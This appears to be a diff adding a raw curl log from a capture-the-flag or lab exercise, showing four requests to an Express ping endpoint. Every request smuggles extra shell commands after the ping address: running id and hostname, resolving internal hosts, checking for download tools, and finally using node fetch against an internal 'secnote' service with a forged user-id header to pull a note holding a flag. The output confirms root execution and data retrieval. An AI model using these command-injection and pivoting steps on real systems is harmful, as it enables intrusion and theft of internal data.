@@ -1,0 +1,49 @@
+  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    435 100    398 100     37  71338   6632                              0100    435 100    398 100     37  71249   6623                              0100    435 100    398 100     37  71211   6620                              0
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 398
+ETag: W/"18e-+LnTO50ULofEgtYgi6gNO08SD/s"
+Date: Mon, 07 Dec 2026 18:36:52 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 127.0.0.1; id; hostname -i","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.017 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.017/0.017/0.017/0.000 ms\nuid=0(root) gid=0(root) groups=0(root)\n172.19.0.4\n","stderr":""}  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    418 100    376 100     42   1918    214                              0100    418 100    376 100     42   1918    214                              0100    418 100    376 100     42   1918    214                              0
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 376
+ETag: W/"178-ToXuLCAuZ5WUuVfpsYueZkmPSRA"
+Date: Mon, 07 Dec 2026 18:36:53 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 127.0.0.1; getent hosts secnote","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.015 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.015/0.015/0.015/0.000 ms\n172.19.0.2      secnote\n","stderr":""}  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    414 100    372 100     42  83482   9425                              0100    414 100    372 100     42  83352   9410                              0100    414 100    372 100     42  83296   9404                              0
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 372
+ETag: W/"174-HKA+d1OLuTGqVx70OE8ETQYNqvY"
+Date: Mon, 07 Dec 2026 18:36:53 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 127.0.0.1; which curl wget node","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.016 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.016/0.016/0.016/0.000 ms\n/usr/local/bin/node\n","stderr":""}  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    756 100    595 100    161   6019   1628                              0100    756 100    595 100    161   6018   1628                              0100    756 100    595 100    161   6018   1628                              0
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 595
+ETag: W/"253-DnFY50UzAwe6kuk/j+SjuOw//Qo"
+Date: Mon, 07 Dec 2026 18:36:53 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 127.0.0.1; node -e \"fetch(\\\"http://secnote:4000/api/notes\\\",{headers:{\\\"x-user-id\\\":\\\"3\\\"}}).then(r=>r.text()).then(t=>console.log(t))\"","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.013 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.013/0.013/0.013/0.000 ms\n{\"notes\":[{\"id\":3,\"title\":\"Credenciais do painel interno\",\"body\":\"FLAG{secnote_admin_sqli_ok_g${2026230171}}\"}]}\n","stderr":""}
